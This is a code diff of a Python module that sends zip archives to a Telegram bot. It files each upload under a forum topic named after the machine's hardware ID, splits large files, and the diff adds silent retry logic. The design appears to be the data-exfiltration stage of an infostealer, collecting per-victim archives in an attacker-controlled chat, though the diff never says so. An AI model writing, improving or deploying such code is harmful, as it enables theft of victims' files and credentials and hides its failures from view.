@@ -1,6 +1,5 @@
-import os
 import io
-import json
+import time
 import requests
 from pathlib import Path
 from .crypto import aes_encrypt
@@ -8,42 +7,50 @@ from .crypto import aes_encrypt
 TELEGRAM_API = "https://api.telegram.org/bot{token}/{method}"
 
 def _ensure_topic(bot_token: str, chat_id: int, hwid: str, cache: dict) -> int | None:
-    """get or create a forum topic named after HWID"""
     if hwid in cache:
         return cache[hwid]
-    r = requests.post(
-        TELEGRAM_API.format(token=bot_token, method="createForumTopic"),
-        data={"chat_id": chat_id, "name": hwid[:128]},
-        timeout=30,
-    )
-    if r.ok:
-        tid = r.json()["result"]["message_thread_id"]
-        cache[hwid] = tid
-        return tid
+    try:
+        r = requests.post(
+            TELEGRAM_API.format(token=bot_token, method="createForumTopic"),
+            data={"chat_id": chat_id, "name": hwid[:128]},
+            timeout=30,
+        )
+        if r.ok:
+            tid = r.json()["result"]["message_thread_id"]
+            cache[hwid] = tid
+            return tid
+    except Exception:
+        pass
     return None
 
 def _send_document(bot_token: str, chat_id: int, thread_id: int | None,
-                   file_bytes: bytes, filename: str, caption: str = ""):
-    files = {"document": (filename, io.BytesIO(file_bytes), "application/octet-stream")}
-    data = {"chat_id": chat_id, "caption": caption[:1024] if caption else ""}
-    if thread_id:
-        data["message_thread_id"] = thread_id
-    r = requests.post(
-        TELEGRAM_API.format(token=bot_token, method="sendDocument"),
-        data=data, files=files, timeout=120,
-    )
-    if r.status_code == 413:
-        return False, "TOO_BIG"
-    if not r.ok:
-        return False, r.text[:200]
-    return True, r.json()
+                   file_bytes: bytes, filename: str, caption: str = "",
+                   retries: int = 3) -> tuple[bool, str]:
+    for attempt in range(retries):
+        try:
+            files = {"document": (filename, io.BytesIO(file_bytes), "application/octet-stream")}
+            data = {"chat_id": chat_id, "caption": caption[:1024] if caption else ""}
+            if thread_id:
+                data["message_thread_id"] = thread_id
+            r = requests.post(
+                TELEGRAM_API.format(token=bot_token, method="sendDocument"),
+                data=data, files=files, timeout=180,
+            )
+            if r.status_code == 413:
+                return False, "TOO_BIG"
+            if r.ok:
+                return True, "OK"
+            if attempt < retries - 1:
+                time.sleep(2 ** attempt)
+        except Exception as e:
+            if attempt < retries - 1:
+                time.sleep(2 ** attempt)
+            else:
+                return False, str(e)
+    return False, "RETRIES_EXHAUSTED"
 
 def send_zip(bot_token: str, chat_id: int, hwid: str, zip_path: Path,
              max_mb: int = 49, cache: dict | None = None) -> list[dict]:
-    """
-    Splits zip if over max_mb. Sends one file per chunk.
-    Returns list of per-chunk results.
-    """
     if cache is None:
         cache = {}
     thread_id = _ensure_topic(bot_token, chat_id, hwid, cache)
@@ -51,6 +58,7 @@ def send_zip(bot_token: str, chat_id: int, hwid: str, zip_path: Path,
     size = zip_path.stat().st_size
     max_bytes = max_mb * 1024 * 1024
     results = []
+
     if size <= max_bytes:
         ok, info = _send_document(
             bot_token, chat_id, thread_id,
@@ -60,7 +68,6 @@ def send_zip(bot_token: str, chat_id: int, hwid: str, zip_path: Path,
         results.append({"ok": ok, "info": info})
         return results
 
-    # split
     with open(zip_path, "rb") as f:
         idx = 1
         total = (size + max_bytes - 1) // max_bytes
